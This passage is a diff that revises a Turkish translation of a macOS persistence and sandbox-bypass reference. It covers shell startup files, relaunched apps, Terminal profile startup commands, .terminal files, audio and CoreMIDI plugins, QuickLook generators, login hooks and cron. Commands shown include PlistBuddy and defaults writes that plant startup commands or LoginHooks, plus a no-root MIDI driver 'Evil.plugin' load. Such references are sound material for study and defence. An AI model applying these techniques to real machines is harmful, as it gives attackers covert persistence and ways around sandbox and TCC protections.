-Gözlemlenen sıra `-c` için `zshenv`; `-ic` için `zshenv zshrc`; `-lc` için `zshenv zprofile zlogin`; `-lic` için `zshenv zprofile zshrc zlogin zlogout` şeklindeydi. `ZDOTDIR` önceden alternatif dizini göstermelidir; rastgele bir dizine dosya yazmak tek başına yeterli değildir.
+Gözlemlenen sıra şöyleydi: `-c`: `zshenv`; `-ic`: `zshenv zshrc`; `-lc`: `zshenv zprofile zlogin`; `-lic`: `zshenv zprofile zshrc zlogin zlogout`. `ZDOTDIR` önceden alternatif dizini göstermelidir; rastgele bir dizine dosya yazmak tek başına yeterli değildir.
 
-[Bash'in başlangıç başvurusu](https://www.gnu.org/software/bash/manual/html_node/Bash-Startup-Files.html), oturum açma kabukları ile etkileşimli kabukları birbirinden ayırır. macOS 26.5.2 test makinesinde, dört kullanıcı başlangıç dosyasının da bulunduğu yalıtılmış bir `HOME` şu sonuçları verdi: `bash -c` → hiçbiri, `bash -ic` → `.bashrc`, `bash -lc` ve `bash -lic` → yalnızca `.bash_profile`. `.bash_profile` kaldırıldığında, oturum açma Bash'i `.bash_login` dosyasını; o da kaldırıldığında `.profile` dosyasını okudu. `BASH_ENV`, etkileşimsiz Bash'i bir dosyaya yönlendirebilir; ancak bu ortam değişkeni çağıran süreçte önceden ayarlanmış olmalıdır. Oturum açma Bash'inden açıkça `exit` komutu verilmesi `~/.bash_logout` dosyasının da yüklenmesine neden olabilir.
+[Bash'in başlangıç başvurusu](https://www.gnu.org/software/bash/manual/html_node/Bash-Startup-Files.html), giriş kabukları ile etkileşimli kabukları birbirinden ayırır. macOS 26.5.2 test makinesinde, dört kullanıcı başlangıç dosyasının tümünü içeren yalıtılmış bir `HOME` şu sonucu verdi: `bash -c` → hiçbiri, `bash -ic` → `.bashrc`, `bash -lc` ve `bash -lic` → yalnızca `.bash_profile`. `.bash_profile` kaldırıldığında, giriş Bash'i `.bash_login`'i; o da kaldırıldığında `.profile`'ı okudu. `BASH_ENV`, etkileşimsiz Bash'i bir dosyaya yönlendirebilir; ancak bu ortam değişkeni çağıran süreçte önceden ayarlanmış olmalıdır. Bir giriş Bash'inden açıkça `exit` komutuyla çıkmak `~/.bash_logout`'un yüklenmesine de neden olabilir.
 
-Yerel `tcsh(1)` kılavuzu, ayrı bir başlangıç sırasını belgeliyor. Geçici bir `HOME` ile `/bin/tcsh -c :`, `.tcshrc` dosyasını; `.tcshrc` yoksa `.cshrc` dosyasını okudu. Geçici bir oturum açma `tcsh` kabuğu `.tcshrc` ve `.login` dosyalarını okudu. Bu kontroller yalnızca geçici dosyalar oluşturup kaldırdı.
+Yerel `tcsh(1)` kılavuzu, ayrı başlangıç sırasını açıklar. Geçici bir `HOME` ile `/bin/tcsh -c :`, `.tcshrc` dosyasını; `.tcshrc` yoksa `.cshrc` dosyasını okur. Geçici bir oturum açma `tcsh` süreci `.tcshrc` ve `.login` dosyalarını okudu. Bu kontroller yalnızca geçici dosyalar oluşturup sildi.
 
-### Yeniden Açılan Uygulamalar
+### <span class="translation-source-anchor" id="re-opened-applications"></span>Yeniden Açılan Uygulamalar
 
 > [!CAUTION]
-> Belirtilen exploit yapılandırmasını yapıp oturumu kapatıp yeniden açmak, hatta yeniden başlatmak bile testlerde uygulamanın çalıştırılmasını sağlamadı. Bu işlemler yapılırken uygulamanın çalışıyor olması gerekebilir.
+> Belirtilen istismar yapılandırılıp oturum kapatılıp yeniden açıldığında, hatta yeniden başlatıldığında bile yapılan testlerde uygulama çalışmadı. Bu işlemler yapılırken uygulamanın çalışır durumda olması gerekebilir.
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0021/](https://theevilbit.github.io/beyond/beyond_0021/)<sup>[[4]](#references)</sup>
+**Yazı**: [https://theevilbit.github.io/beyond/beyond_0021/](https://theevilbit.github.io/beyond/beyond_0021/)<sup>[[4]](#references)</sup>
 
-- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Korumalı alanı atlamak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location"></span>Konum
 
 - **`~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist`**
-  - **Tetikleyici**: Yeniden başlatıldığında uygulamaların yeniden açılması
+  - **Tetikleyici**: Yeniden başlatma sırasında uygulamaların yeniden açılması
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-2"></span>Açıklama ve İstismar
 
-Yeniden açılacak tüm uygulamalar `~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist` plist dosyasındadır<sup>[[4]](#references)</sup>
+Yeniden açılacak tüm uygulamalar plist dosyasının içinde bulunur `~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist`<sup>[[4]](#references)</sup>
 
-Bu nedenle, yeniden açılacak uygulamaların kendi uygulamanızı başlatmasını sağlamak için tek yapmanız gereken **uygulamanızı listeye eklemek**.
+Bu nedenle, yeniden açılan uygulamaların kendi uygulamanızı başlatmasını sağlamak için **uygulamanızı listeye eklemeniz** yeterlidir.
 
-UUID, bu dizini listeleyerek veya `ioreg -rd1 -c IOPlatformExpertDevice | awk -F'"' '/IOPlatformUUID/{print $4}'` komutuyla bulunabilir.
+UUID'yi bu dizini listeleyerek veya `ioreg -rd1 -c IOPlatformExpertDevice | awk -F'"' '/IOPlatformUUID/{print $4}'` ile bulabilirsiniz.
 
 Yeniden açılacak uygulamaları kontrol etmek için şunu çalıştırabilirsiniz:
 
@@ -264,7 +264,7 @@ defaults -currentHost read com.apple.loginwindow TALAppsToRelaunchAtLogin
 plutil -p ~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist
 ```
 
-Bu listeye **bir uygulama eklemek** için şunu kullanabilirsiniz:
+**Bu listeye uygulama eklemek** için şunu kullanabilirsiniz:
 
 ```bash
 # Adding iTerm2
@@ -276,28 +276,28 @@ Bu listeye **bir uygulama eklemek** için şunu kullanabilirsiniz:
     ~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist
 ```
 
-### Terminal Tercihleri
+### <span class="translation-source-anchor" id="terminal-preferences"></span>Terminal Tercihleri
 
 Yazı: [https://theevilbit.github.io/beyond/beyond_0020/](https://theevilbit.github.io/beyond/beyond_0020/)<sup>[[5]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Terminal, kullanıcının FDA izinlerine sahip olmak için kullanılır
+- Korumalı alanı atlamak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC atlatma: [✅](https://emojipedia.org/check-mark-button)
+  - Terminal, onu kullanan kullanıcının FDA izinlerini kullanır.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-1"></span>Konum
 
 - **`~/Library/Preferences/com.apple.Terminal.plist`**
-  - **Tetikleyici**: Başlangıç komutunu içeren Shell ayarlarına sahip profili kullanarak yeni bir Terminal penceresi veya sekmesi açın
+  - **Tetikleyici**: Başlangıç komutunu içeren Kabuk ayarlarına sahip profili kullanarak yeni bir Terminal penceresi veya sekmesi açmak
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-3"></span>Açıklama ve İstismar
 
-**`~/Library/Preferences`** içinde Applications'daki kullanıcının tercihleri saklanır. Bu tercihlerden bazıları, **diğer uygulamaları/script'leri çalıştırmak** için bir yapılandırma içerebilir.<sup>[[5]](#references)</sup>
+**`~/Library/Preferences`** konumunda uygulamalardaki kullanıcı tercihlerinin ayarları saklanır. Bu tercihlerden bazıları **başka uygulamaları/betikleri çalıştırmak** için bir yapılandırma içerebilir.<sup>[[5]](#references)</sup>
 
-Örneğin, Terminal başlangıçta bir komut çalıştırabilir:
+Örneğin Terminal, başlangıçta bir komut çalıştırabilir:
 
 <figure><img src="../images/image (1148).png" alt="" width="495"><figcaption></figcaption></figure>
 
-Bu yapılandırma, **`~/Library/Preferences/com.apple.Terminal.plist`** dosyasına şu şekilde yansır:
+Bu yapılandırma **`~/Library/Preferences/com.apple.Terminal.plist`** dosyasına şu şekilde yansır:
 
 ```bash
 [...]
@@ -315,9 +315,9 @@ Bu yapılandırma, **`~/Library/Preferences/com.apple.Terminal.plist`** dosyası
 [...]
 ```
 
-İlgili profil bir başlangıç komutu içeriyorsa ve Terminal bu tercihi okursa, bu profili kullanan yeni bir oturum komutu çalıştırabilir. [Apple'ın güncel Terminal kılavuzunda](https://support.apple.com/guide/terminal/trmlshll/mac) profil başına **Shell → Startup** komutu belgelenmiştir. Bu profili kullanan yeni bir oturum açmadan Terminal'i açmak yeterli değildir. Aşağıdaki tercih düzenlemeleri araştırma Mac'inde **uygulanmadı**.
+İlgili profil bir başlangıç komutu içeriyorsa ve Terminal bu tercihi okursa, bu profili kullanan yeni bir oturum söz konusu komutu çalıştırabilir. [Apple'ın güncel Terminal kılavuzu](https://support.apple.com/guide/terminal/trmlshll/mac), profil başına **Kabuk → Başlangıç** komutunu belgeliyor. Bu profili kullanan yeni bir oturum başlatmadan Terminal'i yalnızca açmak yeterli değildir. Aşağıdaki tercih düzenlemeleri araştırma Mac'inde **çalıştırılmadı** .
 
-Bunu CLI'dan ekleyebilirsiniz:
+Bunu komut satırından şöyle ekleyebilirsiniz:
 
 ```bash
 # Add
@@ -328,22 +328,22 @@ Bunu CLI'dan ekleyebilirsiniz:
 /usr/libexec/PlistBuddy -c "Set :\"Window Settings\":\"Basic\":\"CommandString\" ''" $HOME/Library/Preferences/com.apple.Terminal.plist
 ```
 
-### Terminal Scripts / Diğer dosya uzantıları
+### <span class="translation-source-anchor" id="terminal-scripts--other-file-extensions"></span>Terminal Betikleri / Diğer dosya uzantıları
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Terminal, kullanıcı tarafından kullanıldığında kullanıcının FDA izinlerine sahip olur
+- Korumalı alanı atlamak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC atlatma: [✅](https://emojipedia.org/check-mark-button)
+  - Terminal'in, kullanan kullanıcının FDA izinlerine sahip olması
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-2"></span>Konum
 
 - **Herhangi bir yer**
-  - **Tetikleyici**: İlgili `.terminal`, `.command` veya `.tool` dosyasını açmak
+  - **Tetikleyici**: Belirli `.terminal`, `.command` veya `.tool` dosyasını açmak
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-4"></span>Açıklama ve İstismar
 
-Kullanıcı bir **`.terminal`** ayar dosyasını açarsa Terminal, profili üzerinden bir oturum oluşturabilir; çalıştırılabilir **`.command`** ve **`.tool`** dosyaları da Terminal'de açılabilir. Bu, Terminal'i yalnızca açmaktan kaynaklanan bir çalıştırma değil, dosyayı açıkça açmaya bağlı bir tetikleyicidir. Devralınan TCC erişimi, Terminal'in sahip olduğu gerçek izinlere ve gerçekleştirilmeye çalışılan işleme bağlıdır. Aşağıdaki tarihsel örnek araştırma Mac'inde çalıştırılmadı.
+Bir kullanıcı **`.terminal`** ayar dosyasını açarsa Terminal, dosyanın profilinden bir oturum oluşturabilir; çalıştırılabilir **`.command`** ve **`.tool`** dosyaları da Terminal'de açılabilir. Bu, açık bir dosya açma tetikleyicisidir; Terminal'i yalnızca açmakla çalıştırma gerçekleşmez. Devralınan TCC erişimi, Terminal'e gerçekten verilmiş izinlere ve gerçekleştirilmeye çalışılan işleme bağlıdır. Aşağıdaki tarihî örnek araştırma Mac'inde çalıştırılmadı.
 
-Şöyle deneyin:
+Şununla deneyin:
 
 ```bash
 # Prepare the payload
@@ -373,61 +373,61 @@ open /tmp/test.terminal
 rm -f /tmp/test.terminal /tmp/ht-terminal-file-marker
 ```
 
-Ayrıca normal shell script içeriğine sahip **`.command`**, **`.tool`** uzantılarını da kullanabilirsiniz; bunlar da Terminal'de açılır.
+Normal kabuk betiği içeriğiyle **`.command`** ve **`.tool`** uzantılarını da kullanabilirsiniz; bunlar da Terminal'de açılır.
 
 > [!CAUTION]
-> Terminal'in **Full Disk Access** izni varsa bu işlemi tamamlayabilir (yürütülen komutun bir Terminal penceresinde görüneceğini unutmayın).
+> Terminal'de **Tam Disk Erişimi** varsa bu işlemi tamamlayabilir (çalıştırılan komutun bir Terminal penceresinde görüneceğini unutmayın).
 
-### Ses Eklentileri
+### <span class="translation-source-anchor" id="audio-plugins"></span>Ses Eklentileri
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0013/](https://theevilbit.github.io/beyond/beyond_0013/)<sup>[[6]](#references)</sup>\
-Writeup: [https://posts.specterops.io/audio-unit-plug-ins-896d3434a882](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)<sup>[[7]](#references)</sup>
+Teknik yazı: [https://theevilbit.github.io/beyond/beyond_0013/](https://theevilbit.github.io/beyond/beyond_0013/)<sup>[[6]](#references)</sup>\
+Yazı: [https://posts.specterops.io/audio-unit-plug-ins-896d3434a882](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)<sup>[[7]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [🟠](https://emojipedia.org/large-orange-circle)
+- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC'yi aşma: [🟠](https://emojipedia.org/large-orange-circle)
   - Ek TCC erişimi elde edebilirsiniz
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-3"></span>Konum
 
 - **`/Library/Audio/Plug-Ins/HAL`**
-  - Root gerekir
-  - **Tetikleyici**: Core Audio sunucusu uyumlu bir HAL aygıt eklentisini yükler; sunucunun yeniden başlatılması eklentinin yeniden keşfedilmesine neden olabilir
+  - Root erişimi gerekli
+  - **Tetikleyici**: Core Audio sunucusu uyumlu bir HAL aygıt eklentisini yükler; sunucunun yeniden başlatılması yeniden keşfi tetikleyebilir
 - **`/Library/Audio/Plug-ins/Components`**
-  - Root gerekir
-  - **Tetikleyici**: Bir ses host'u yüklenmiş Audio Unit'i keşfeder ve başlatır
+  - Root erişimi gerekli
+  - **Tetikleyici**: Bir ses ana makinesi, yüklenen Audio Unit'i keşfeder ve örneğini oluşturur
 - **`~/Library/Audio/Plug-ins/Components`**
-  - **Tetikleyici**: Bir ses host'u yüklenmiş Audio Unit'i keşfeder ve başlatır
+  - **Tetikleyici**: Bir ses ana makinesi, yüklenen Audio Unit'i keşfeder ve örneğini oluşturur
 - **`/System/Library/Components`**
-  - Apple tarafından sağlanan, sistem tarafından korunan konum
-  - **Tetikleyici**: Bir ses host'u eşleşen bir sistem bileşenini başlatır
+  - Apple tarafından sağlanan, sistem korumalı konum
+  - **Tetikleyici**: Bir ses ana makinesi, eşleşen bir sistem bileşeninin örneğini oluşturur
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="description"></span>Açıklama
 
-Önceki writeup'lara göre **bazı ses eklentilerini derleyip** yükletmek mümkündür.<sup>[[6]](#references)[[7]](#references)</sup>
+Önceki yazılara göre, **bazı ses eklentilerini derlemek** ve yüklenmelerini sağlamak mümkün.<sup>[[6]](#references)[[7]](#references)</sup>
 
-HAL aygıt eklentileri ve Audio Unit'ler farklı yükleme yolları kullanır. [Apple'ın Audio Unit barındırma kılavuzunda](https://developer.apple.com/library/archive/documentation/MusicAudio/Conceptual/CoreAudioOverview/ARoadmaptoCommonTasks/ARoadmaptoCommonTasks.html) belirtildiği üzere, host'un bir bileşeni bulup başlatması gerekir; bileşeni bir tarama dizinine kopyalamak veya `coreaudiod`'u yeniden başlatmak tek başına çalıştırıldığını kanıtlamaz. AUv2 eklentileri host sürecinde çalışırken, [Apple'ın güncel Audio Unit kılavuzunda](https://developer.apple.com/documentation/audiotoolbox/incorporating-audio-effects-and-instruments) belirtildiği üzere, macOS'ta AUv3 varsayılan olarak ayrı bir süreçte çalışır. İmza, sandbox ve library validation denetimleri host'a bağlıdır. Araştırma Mac'ine hiçbir ses eklentisi yüklenmedi veya çalıştırılmadı.
+HAL aygıt eklentileri ve Audio Unit'ler farklı yükleme yollarını kullanır. [Apple'ın Audio Unit barındırma kılavuzu](https://developer.apple.com/library/archive/documentation/MusicAudio/Conceptual/CoreAudioOverview/ARoadmaptoCommonTasks/ARoadmaptoCommonTasks.html) bir ana makinenin bir bileşeni bulup örneğini oluşturması gerektiğini söylüyor; bileşeni bir tarama dizinine kopyalamak veya `coreaudiod`'u yeniden başlatmak, tek başına çalıştırıldığını kanıtlamaz. AUv2 eklentileri ana makine sürecinde çalışırken, [Apple'ın güncel Audio Unit yönergelerine](https://developer.apple.com/documentation/audiotoolbox/incorporating-audio-effects-and-instruments) göre macOS'ta AUv3 varsayılan olarak ayrı bir süreçte çalışır. İmza, sandbox ve kitaplık doğrulama engelleri ana makineye bağlıdır. Araştırma Mac'ine hiçbir ses eklentisi yüklenmedi veya çalıştırılmadı.
 
-### CoreMIDI Sürücüleri (MIDIServer)
+### <span class="translation-source-anchor" id="coremidi-drivers-midiserver"></span>CoreMIDI Sürücüleri (MIDIServer)
 
-Writeup: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
+Yazı: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Kodunuz uygulamanızın sandbox'ında değil, `MIDIServer` sürecinde çalışır
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - `MIDIServer` kendi `seatbelt` sandbox profiliyle çalışır
+- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Kodunuz uygulamanızın sandbox'ında değil, `MIDIServer` sürecinin içinde çalışır
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
+  - `MIDIServer` kendi `seatbelt` sandbox profili altında çalışır
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-4"></span>Konum
 
 - **`~/Library/Audio/MIDI Drivers/*.plugin`**
-  - Root gerekmez (kullanıcı tarafından yazılabilir)
-  - **Tetikleyici**: `MIDIServer` (yeniden)başlar. CoreMIDI'yi herhangi bir süreç ilk kez kullandığında isteğe bağlı olarak başlatılır (`Audio MIDI Setup`, GarageBand, bir DAW veya WebMIDI kullanan bir sayfa açıldığında)
+  - Root gerekmez (kullanıcının yazabildiği)
+  - **Tetikleyici**: `MIDIServer` başlatıldığında (veya yeniden başlatıldığında). İlk kez herhangi bir işlem CoreMIDI'yi kullandığında ( *Audio MIDI Setup*, GarageBand, bir DAW veya WebMIDI kullanan bir sayfa açıldığında) istek üzerine başlatılır.
 - **`/Library/Audio/MIDI Drivers/*.plugin`**
   - Root gerekir
   - **Tetikleyici**: yukarıdakiyle aynı
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-5"></span>Açıklama ve İstismar
 
-Apple'ın `MIDIServer`'ı (`/System/Library/Frameworks/CoreMIDI.framework/MIDIServer`), `Audio/MIDI Drivers` dizinlerinden MIDI **sürücü** bundle'larını yükler. İkili dosya Apple tarafından imzalanmıştır, ancak `com.apple.security.cs.disable-library-validation` yetkisiyle birlikte gelir; bu nedenle **imzasız veya farklı bir takımla ad-hoc imzalanmış** bir bundle'ı yükleyerek **root olmadan** Apple'a ait ayrı bir süreç içinde kod yürütülmesini sağlar.<sup>[[53]](#references)</sup>
+Apple'ın `MIDIServer`'ı (`/System/Library/Frameworks/CoreMIDI.framework/MIDIServer`), MIDI **sürücü** paketlerini `Audio/MIDI Drivers` dizinlerinden yükler. İkili dosya Apple tarafından imzalanmıştır ancak `com.apple.security.cs.disable-library-validation` yetkisiyle birlikte gelir; bu nedenle **imzasız veya başka bir ekip tarafından geçici olarak imzalanmış** bir paketi yükleyerek ayrı bir Apple'a ait işlemde **root olmadan** kod yürütülmesini sağlar.<sup>[[53]](#references)</sup>
 
 macOS 26'da doğrulandı (salt okunur):
 
@@ -438,22 +438,22 @@ codesign -d --entitlements :- /System/Library/Frameworks/CoreMIDI.framework/MIDI
   | grep disable-library-validation              # -> com.apple.security.cs.disable-library-validation
 ```
 
-Bir driver, `MIDIDriverInterface` factory'sini dışa aktaran standart bir bundle'dır; payload'u factory/constructor içine yerleştirmek, `MIDIServer` driver'ları numaralandırır numaralandırmaz çalışmasını sağlar. Derleyin, `~/Library/Audio/MIDI Drivers/Evil.plugin` konumuna bırakın ve logout/reboot yapmadan yüklenmesini tetikleyin:
+Sürücü, `MIDIDriverInterface` fabrikasını dışa aktaran standart bir pakettir; yükü fabrika/kurucuya yerleştirmek, `MIDIServer` sürücüleri numaralandırır numaralandırmaz çalışmasını sağlar. Paketi derleyip `~/Library/Audio/MIDI Drivers/Evil.plugin` konumuna bırakın, ardından oturumu kapatmadan veya yeniden başlatmadan yüklemeyi tetikleyin:
 
 ```bash
 # starts MIDIServer, which scans the driver directories
 open -a "Audio MIDI Setup"
 ```
 
-### QuickLook Plugins
+### <span class="translation-source-anchor" id="quicklook-plugins"></span>QuickLook Eklentileri
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0012/](https://theevilbit.github.io/beyond/beyond_0012/)<sup>[[8]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0012/](https://theevilbit.github.io/beyond/beyond_0012/)<sup>[[8]](#references)</sup>
 
-- Sandbox'u bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [🟠](https://emojipedia.org/large-orange-circle)
+- Sandbox'ı atlamak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC atlatma: [🟠](https://emojipedia.org/large-orange-circle)
   - Ek TCC erişimi elde edebilirsiniz
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-5"></span>Konum
 
 - `/System/Library/QuickLook`
 - `/Library/QuickLook`
@@ -461,30 +461,30 @@ Writeup: [https://theevilbit.github.io/beyond/beyond_0012/](https://theevilbit.g
 - `/Applications/AppNameHere/Contents/Library/QuickLook/`
 - `~/Applications/AppNameHere/Contents/Library/QuickLook/`
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-6"></span>Açıklama ve İstismar
 
-QuickLook plugin'leri, **bir dosyanın önizlemesini tetiklediğinizde** (dosya Finder'da seçiliyken boşluk tuşuna basın) ve **bu dosya türünü destekleyen bir plugin** yüklüyse çalıştırılabilir.<sup>[[8]](#references)</sup>
+QuickLook eklentileri, **bir dosyanın önizlemesini tetiklediğinizde** (Finder'da dosya seçiliyken boşluk çubuğuna basın) ve **bu dosya türünü destekleyen bir eklenti** yüklüyse çalıştırılabilir.<sup>[[8]](#references)</sup>
 
-Kendi QuickLook plugin'inizi derleyip yüklemek için önceki konumlardan birine yerleştirebilir, ardından desteklenen bir dosyaya gidip çalıştırmak için boşluk tuşuna basabilirsiniz.
+Kendi QuickLook eklentinizi derleyip yüklemek üzere önceki konumlardan birine yerleştirebilir, ardından desteklenen bir dosyaya gidip çalıştırmak için boşluk çubuğuna basabilirsiniz.
 
-Bu yollar, eski `.qlgenerator` paketlerine karşılık gelir; [Apple'ın Quick Look mimarisi kılavuzu](https://developer.apple.com/library/archive/documentation/UserExperience/Conceptual/Quicklook_Programming_Guide/Articles/QLArchitecture.html), arama sırasını ve eşleşen dosya türlerini açıklar. Güncel Quick Look **app extension**'ları bir uygulamayla paketlenir ve farklı kayıt ve çalıştırma kurallarına sahiptir. Bir generator'ın mevcut olması, tür seçimini kazanacağını veya kodunun doğrudan Finder'da çalışacağını kanıtlamaz. Eski generator yolu belgeler ve dizinlerin varlığı üzerinden incelendi; araştırma Mac'inde hiçbir generator yüklenmedi veya çalıştırılmadı.
+Bu yollar, eski `.qlgenerator` paketlerine karşılık gelir; [Apple'ın Quick Look mimarisi kılavuzu](https://developer.apple.com/library/archive/documentation/UserExperience/Conceptual/Quicklook_Programming_Guide/Articles/QLArchitecture.html) arama sırasını ve eşleşen dosya türlerini açıklar. Güncel Quick Look **uygulama uzantıları** bir uygulamayla birlikte paketlenir ve farklı kayıt ve yürütme kurallarına tabidir. Bir oluşturucunun mevcut olması, tür seçiminde kazandığını veya kodunun Finder'ın kendisinde çalıştığını göstermez. Eski oluşturucu yolu, belgeler ve dizinlerin varlığı incelenerek değerlendirildi; araştırma Mac'ine hiçbir oluşturucu yüklenmedi veya yüklenerek çalıştırılmadı.
 
-### ~~Login/Logout Hooks~~
+### <span class="translation-source-anchor" id="loginlogout-hooks"></span>~~Giriş/Çıkış Kancaları~~
 
 > [!CAUTION]
-> Bu bende çalışmadı; ne kullanıcı LoginHook'u ne de root LogoutHook'u
+> Kullanıcı LoginHook'u ya da root LogoutHook'u ile denedim ama işe yaramadı.
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0022/](https://theevilbit.github.io/beyond/beyond_0022/)<sup>[[9]](#references)</sup>
+**Yazı**: [https://theevilbit.github.io/beyond/beyond_0022/](https://theevilbit.github.io/beyond/beyond_0022/)<sup>[[9]](#references)</sup>
 
-- Sandbox'u bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC'yi atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-6"></span>Konum
 
-- `defaults write com.apple.loginwindow LoginHook /Users/$USER/hook.sh` gibi bir komutu çalıştırabilmeniz gerekir
-  - `~/Library/Preferences/com.apple.loginwindow.plist` içinde bulunur
+- `defaults write com.apple.loginwindow LoginHook /Users/$USER/hook.sh` gibi bir şeyi çalıştırabilmeniz gerekir
+  - `Lo` `~/Library/Preferences/com.apple.loginwindow.plist` içinde bulunur
 
-Bunlar kullanım dışı bırakılmıştır, ancak bir kullanıcı oturum açtığında komut çalıştırmak için kullanılabilir.<sup>[[9]](#references)</sup>
+Kullanımdan kaldırılmıştır ancak kullanıcı giriş yaptığında komut çalıştırmak için kullanılabilir.<sup>[[9]](#references)</sup>
 
 ```bash
 cat > $HOME/hook.sh << EOF
@@ -496,7 +496,7 @@ defaults write com.apple.loginwindow LoginHook /Users/$USER/hook.sh
 defaults write com.apple.loginwindow LogoutHook /Users/$USER/hook.sh
 ```
 
-Bu ayar `/Users/$USER/Library/Preferences/com.apple.loginwindow.plist` dosyasında saklanır.
+Bu ayar `/Users/$USER/Library/Preferences/com.apple.loginwindow.plist` konumunda saklanır
 
 ```bash
 defaults read /Users/$USER/Library/Preferences/com.apple.loginwindow.plist
@@ -517,44 +517,44 @@ defaults delete com.apple.loginwindow LoginHook
 defaults delete com.apple.loginwindow LogoutHook
 ```
 
-Root kullanıcısınınki **`/private/var/root/Library/Preferences/com.apple.loginwindow.plist`** konumunda saklanır
+Root kullanıcısına ait olanı **`/private/var/root/Library/Preferences/com.apple.loginwindow.plist`** konumunda saklanır
 
-## Conditional Sandbox Bypass
+## <span class="translation-source-anchor" id="conditional-sandbox-bypass"></span>Koşullu Sandbox Atlatma
 
 > [!TIP]
-> Burada, **sandbox bypass** için kullanışlı başlangıç konumlarını bulabilirsiniz. Bu konumlar, bir şeyi **dosyaya yazarak** ve belirli **programların yüklü olması**, **“alışılmadık” kullanıcı** eylemleri veya ortamlar gibi pek yaygın olmayan koşulları **bekleyerek** çalıştırmanıza olanak tanır.
+> Burada, **sandbox'ı atlatmak** için işe yarayan ve bir şeyi yalnızca **bir dosyaya yazarak** çalıştırmanıza olanak tanıyan; belirli **programların yüklü olması, "alışılmadık" kullanıcı** eylemleri veya ortamları gibi pek yaygın olmayan koşulları **bekleyen** başlangıç konumlarını bulabilirsiniz.
 
 ### Cron
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0004/](https://theevilbit.github.io/beyond/beyond_0004/)<sup>[[10]](#references)</sup>
+**Yazı**: [https://theevilbit.github.io/beyond/beyond_0004/](https://theevilbit.github.io/beyond/beyond_0004/)<sup>[[10]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak `crontab` binary'sini çalıştırabiliyor olmanız gerekir
+- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak `crontab` ikilisini çalıştırabilmeniz gerekir
   - Ya da root olmanız gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC'yi atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-7"></span>Konum
 
 - **`/usr/lib/cron/tabs/`**
   - Doğrudan yazma erişimi için root gerekir. `crontab <file>` komutunu çalıştırabiliyorsanız root gerekmez
-  - **Tetikleyici**: Yüklenen crontab içindeki zamanlama. `at` ve `periodic`, aşağıda açıklanan ayrı mekanizmalardır.
+  - **Tetikleyici**: Yüklü crontab'daki zamanlama. `at` ve `periodic` aşağıda ayrı mekanizmalardır.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-7"></span>Açıklama ve İstismar
 
-**Mevcut kullanıcının** cron job'larını şu komutla listeleyin:
+**Geçerli kullanıcının** cron işlerini şu komutla listeleyin:
 
 ```bash
 crontab -l
 ```
 
